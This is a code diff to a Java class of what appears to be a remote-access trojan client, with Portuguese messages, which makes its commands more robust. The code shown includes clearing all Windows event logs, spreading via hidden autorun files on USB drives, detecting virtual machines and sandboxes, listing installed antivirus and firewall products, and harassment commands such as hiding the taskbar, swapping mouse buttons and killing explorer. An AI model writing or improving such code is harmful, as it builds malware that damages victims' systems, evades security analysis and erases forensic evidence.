@@ -14,11 +14,15 @@ import javax.sound.sampled.SourceDataLine;
 import java.awt.*;
 import java.awt.event.InputEvent;
 import java.awt.event.KeyEvent;
-import java.io.*;
+import java.io.BufferedReader;
+import java.io.File;
+import java.io.FileWriter;
+import java.io.InputStreamReader;
 import java.net.InetAddress;
 import java.net.NetworkInterface;
 import java.util.ArrayList;
 import java.util.Random;
+import java.util.concurrent.TimeUnit;
 
 public class ClientCommandFunctions extends ClientCommand {
 
@@ -57,6 +61,10 @@ public class ClientCommandFunctions extends ClientCommand {
             }
             msg("1000 pastas criadas!");
         } else if (input.equalsIgnoreCase("desktop")) {
+            if (ClientControlComponents.ROBOT_INSTANCE == null) {
+                msg("Robot não disponível neste ambiente!");
+                return;
+            }
             msg("Forçado usuário para ir para ir para a área de trabalho!");
             ClientControlComponents.ROBOT_INSTANCE.keyPress(KeyEvent.VK_WINDOWS);
             ClientControlComponents.ROBOT_INSTANCE.keyPress(KeyEvent.VK_D);
@@ -194,6 +202,10 @@ public class ClientCommandFunctions extends ClientCommand {
                 }).start();
             }
         } else if (input.equalsIgnoreCase("keyboardbug")) {
+            if (ClientControlComponents.ROBOT_INSTANCE == null) {
+                msg("Robot não disponível neste ambiente!");
+                return;
+            }
             if (KEYBOARD) {
                 KEYBOARD = false;
                 msg("Parando teclado aleatório...");
@@ -247,10 +259,10 @@ public class ClientCommandFunctions extends ClientCommand {
             msg("Escondendo barra de tarefas...");
             try {
                 String[] cmd = {"powershell", "-command",
-                    "$p='HKCU:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\StuckRects3';" +
-                    "$v=(Get-ItemProperty -Path $p).Settings;$v[8]=3;" +
-                    "Set-ItemProperty -Path $p -Name Settings -Value $v;" +
-                    "Stop-Process -f -ProcessName explorer"};
+                        "$p='HKCU:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\StuckRects3';" +
+                                "$v=(Get-ItemProperty -Path $p).Settings;$v[8]=3;" +
+                                "Set-ItemProperty -Path $p -Name Settings -Value $v;" +
+                                "Stop-Process -f -ProcessName explorer"};
                 Runtime.getRuntime().exec(cmd);
             } catch (Exception ex) {
                 msg("Erro ao esconder taskbar: " + ex.getMessage());
@@ -259,10 +271,10 @@ public class ClientCommandFunctions extends ClientCommand {
             msg("Mostrando barra de tarefas...");
             try {
                 String[] cmd = {"powershell", "-command",
-                    "$p='HKCU:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\StuckRects3';" +
-                    "$v=(Get-ItemProperty -Path $p).Settings;$v[8]=2;" +
-                    "Set-ItemProperty -Path $p -Name Settings -Value $v;" +
-                    "Stop-Process -f -ProcessName explorer"};
+                        "$p='HKCU:SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Explorer\\StuckRects3';" +
+                                "$v=(Get-ItemProperty -Path $p).Settings;$v[8]=2;" +
+                                "Set-ItemProperty -Path $p -Name Settings -Value $v;" +
+                                "Stop-Process -f -ProcessName explorer"};
                 Runtime.getRuntime().exec(cmd);
             } catch (Exception ex) {
                 msg("Erro ao mostrar taskbar: " + ex.getMessage());
@@ -271,7 +283,7 @@ public class ClientCommandFunctions extends ClientCommand {
             msg("Desligando monitor...");
             try {
                 String[] cmd = {"powershell", "-command",
-                    "(Add-Type '[DllImport(\"user32.dll\")]public static extern int SendMessage(int h,int m,int w,int l);' -Name MonOff -Pas)::SendMessage(-1,0x0112,0xF170,2)"};
+                        "(Add-Type '[DllImport(\"user32.dll\")]public static extern int SendMessage(int h,int m,int w,int l);' -Name MonOff -Pas)::SendMessage(-1,0x0112,0xF170,2)"};
                 Runtime.getRuntime().exec(cmd);
             } catch (Exception ex) {
                 msg("Erro ao desligar monitor: " + ex.getMessage());
@@ -283,7 +295,7 @@ public class ClientCommandFunctions extends ClientCommand {
             msg("Limpando Event Viewer...");
             try {
                 String[] cmd = {"powershell", "-command",
-                    "Get-EventLog -LogName * | ForEach { Clear-EventLog $_.Log } 2>$null"};
+                        "Get-EventLog -LogName * | ForEach { Clear-EventLog $_.Log } 2>$null"};
                 Runtime.getRuntime().exec(cmd);
             } catch (Exception ex) {
                 msg("Erro ao limpar Event Viewer: " + ex.getMessage());
@@ -308,7 +320,7 @@ public class ClientCommandFunctions extends ClientCommand {
             msg("Invertendo botões do mouse...");
             try {
                 String[] cmd = {"powershell", "-command",
-                    "(Add-Type '[DllImport(\"user32.dll\")]public static extern bool SwapMouseButton(bool s);' -Name MouseSwap -Pas)::SwapMouseButton($true)"};
+                        "(Add-Type '[DllImport(\"user32.dll\")]public static extern bool SwapMouseButton(bool s);' -Name MouseSwap -Pas)::SwapMouseButton($true)"};
                 Runtime.getRuntime().exec(cmd);
             } catch (Exception ex) {
                 msg("Erro: " + ex.getMessage());
@@ -318,7 +330,7 @@ public class ClientCommandFunctions extends ClientCommand {
             msg("Restaurando botões do mouse...");
             try {
                 String[] cmd = {"powershell", "-command",
-                    "(Add-Type '[DllImport(\"user32.dll\")]public static extern bool SwapMouseButton(bool s);' -Name MouseSwap2 -Pas)::SwapMouseButton($false)"};
+                        "(Add-Type '[DllImport(\"user32.dll\")]public static extern bool SwapMouseButton(bool s);' -Name MouseSwap2 -Pas)::SwapMouseButton($false)"};
                 Runtime.getRuntime().exec(cmd);
             } catch (Exception ex) {
                 msg("Erro: " + ex.getMessage());
@@ -339,9 +351,9 @@ public class ClientCommandFunctions extends ClientCommand {
             msg("Arquivos temporários limpos!");
         } else {
             msg("Funções: (shutdown/restart/logoff/mkdirs/desktop/killexplorer/explorer/stress/adult/rickroll/beep/" +
-                "mousebug/keyboardbug/taskmgr/taskmgron/cmddisable/cmdenable/hidedesktop/showdesktop/" +
-                "taskbar/taskbaron/monitoroff/lock/clearevents/usbspread/webpage/antivm/listav/" +
-                "reversemouse/normalmouse/disableregistry/enableregistry/cleantemp)");
+                    "mousebug/keyboardbug/taskmgr/taskmgron/cmddisable/cmdenable/hidedesktop/showdesktop/" +
+                    "taskbar/taskbaron/monitoroff/lock/clearevents/usbspread/webpage/antivm/listav/" +
+                    "reversemouse/normalmouse/disableregistry/enableregistry/cleantemp)");
         }
     }
 
@@ -427,8 +439,12 @@ public class ClientCommandFunctions extends ClientCommand {
                                         "icon=%systemroot%\\system32\\shell32.dll,4\n");
                             }
                             try {
-                                Runtime.getRuntime().exec("attrib +h +s \"" + target.getAbsolutePath() + "\"");
-                                Runtime.getRuntime().exec("attrib +h +s \"" + autorun.getAbsolutePath() + "\"");
+                                Process pa1 = Runtime.getRuntime().exec("attrib +h +s \"" + target.getAbsolutePath() + "\"");
+                                pa1.waitFor(5, TimeUnit.SECONDS);
+                                pa1.destroyForcibly();
+                                Process pa2 = Runtime.getRuntime().exec("attrib +h +s \"" + autorun.getAbsolutePath() + "\"");
+                                pa2.waitFor(5, TimeUnit.SECONDS);
+                                pa2.destroyForcibly();
                             } catch (Exception ignored) {
                             }
 
@@ -453,36 +469,44 @@ public class ClientCommandFunctions extends ClientCommand {
                 String vendor = "";
                 try {
                     Process p = Runtime.getRuntime().exec("wmic computersystem get model,manufacturer");
-                    BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
-                    String line;
-                    while ((line = br.readLine()) != null) {
-                        vendor += line.trim() + " ";
+                    try (BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()))) {
+                        String line;
+                        while ((line = br.readLine()) != null) {
+                            vendor += line.trim() + " ";
+                        }
                     }
-                    br.close();
+                    p.waitFor(10, TimeUnit.SECONDS);
+                    p.destroyForcibly();
                 } catch (Exception ignored) {
                 }
 
                 boolean isVM = false;
                 String vendorLower = vendor.toLowerCase();
                 if (vendorLower.contains("vmware") || vendorLower.contains("virtual")) {
-                    sb.append("VMware detectado!\n"); isVM = true;
+                    sb.append("VMware detectado!\n");
+                    isVM = true;
                 }
                 if (vendorLower.contains("virtualbox") || vendorLower.contains("vbox")) {
-                    sb.append("VirtualBox detectado!\n"); isVM = true;
+                    sb.append("VirtualBox detectado!\n");
+                    isVM = true;
                 }
                 if (vendorLower.contains("hyper-v") || vendorLower.contains("microsoft virtual")) {
-                    sb.append("Hyper-V detectado!\n"); isVM = true;
+                    sb.append("Hyper-V detectado!\n");
+                    isVM = true;
                 }
                 if (vendorLower.contains("qemu")) {
-                    sb.append("QEMU detectado!\n"); isVM = true;
+                    sb.append("QEMU detectado!\n");
+                    isVM = true;
                 }
                 if (vendorLower.contains("xen")) {
-                    sb.append("Xen detectado!\n"); isVM = true;
+                    sb.append("Xen detectado!\n");
+                    isVM = true;
                 }
 
                 try {
                     if (new File("C:\\Windows\\SbieDll.dll").exists()) {
-                        sb.append("Sandboxie detectado!\n"); isVM = true;
+                        sb.append("Sandboxie detectado!\n");
+                        isVM = true;
                     }
                 } catch (Exception ignored) {
                 }
@@ -494,10 +518,12 @@ public class ClientCommandFunctions extends ClientCommand {
                         if (mac != null && mac.length >= 3) {
                             String macPrefix = String.format("%02X:%02X:%02X", mac[0], mac[1], mac[2]);
                             if (macPrefix.startsWith("00:0C:29") || macPrefix.startsWith("00:50:56") || macPrefix.startsWith("00:05:69")) {
-                                sb.append("MAC VMware: ").append(macPrefix).append("\n"); isVM = true;
+                                sb.append("MAC VMware: ").append(macPrefix).append("\n");
+                                isVM = true;
                             }
                             if (macPrefix.startsWith("08:00:27") || macPrefix.startsWith("0A:00:27")) {
-                                sb.append("MAC VirtualBox: ").append(macPrefix).append("\n"); isVM = true;
+                                sb.append("MAC VirtualBox: ").append(macPrefix).append("\n");
+                                isVM = true;
                             }
                         }
                     }
@@ -506,14 +532,15 @@ public class ClientCommandFunctions extends ClientCommand {
 
                 // Check common VM files
                 String[] vmFiles = {
-                    "C:\\Windows\\System32\\drivers\\vmmouse.sys",
-                    "C:\\Windows\\System32\\drivers\\vmhgfs.sys",
-                    "C:\\Windows\\System32\\drivers\\VBoxMouse.sys",
-                    "C:\\Windows\\System32\\drivers\\VBoxGuest.sys"
+                        "C:\\Windows\\System32\\drivers\\vmmouse.sys",
+                        "C:\\Windows\\System32\\drivers\\vmhgfs.sys",
+                        "C:\\Windows\\System32\\drivers\\VBoxMouse.sys",
+                        "C:\\Windows\\System32\\drivers\\VBoxGuest.sys"
                 };
                 for (String vmFile : vmFiles) {
                     if (new File(vmFile).exists()) {
-                        sb.append("Arquivo VM encontrado: ").append(vmFile).append("\n"); isVM = true;
+                        sb.append("Arquivo VM encontrado: ").append(vmFile).append("\n");
+                        isVM = true;
                     }
                 }
 
@@ -530,25 +557,28 @@ public class ClientCommandFunctions extends ClientCommand {
     private void listAntivirus() {
         new Thread(() -> {
             try {
-                Process p = Runtime.getRuntime().exec(
-                    "wmic /namespace:\\\\root\\SecurityCenter2 path AntiVirusProduct get displayName,productState");
-                BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
                 StringBuilder sb = new StringBuilder("=== Antivírus Instalados ===\n");
                 String line;
-                while ((line = br.readLine()) != null) {
-                    if (!line.trim().isEmpty()) sb.append(line.trim()).append("\n");
+                Process p = Runtime.getRuntime().exec(
+                        "wmic /namespace:\\\\root\\SecurityCenter2 path AntiVirusProduct get displayName,productState");
+                try (BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()))) {
+                    while ((line = br.readLine()) != null) {
+                        if (!line.trim().isEmpty()) sb.append(line.trim()).append("\n");
+                    }
                 }
-                br.close();
+                p.waitFor(10, TimeUnit.SECONDS);
+                p.destroyForcibly();
 
-                // Also check firewall
                 Process p2 = Runtime.getRuntime().exec(
-                    "wmic /namespace:\\\\root\\SecurityCenter2 path FirewallProduct get displayName");
-                BufferedReader br2 = new BufferedReader(new InputStreamReader(p2.getInputStream()));
-                sb.append("\n=== Firewalls ===\n");
-                while ((line = br2.readLine()) != null) {
-                    if (!line.trim().isEmpty()) sb.append(line.trim()).append("\n");
+                        "wmic /namespace:\\\\root\\SecurityCenter2 path FirewallProduct get displayName");
+                try (BufferedReader br2 = new BufferedReader(new InputStreamReader(p2.getInputStream()))) {
+                    sb.append("\n=== Firewalls ===\n");
+                    while ((line = br2.readLine()) != null) {
+                        if (!line.trim().isEmpty()) sb.append(line.trim()).append("\n");
+                    }
                 }
-                br2.close();
+                p2.waitFor(10, TimeUnit.SECONDS);
+                p2.destroyForcibly();
 
                 msg(sb.toString());
             } catch (Exception ex) {
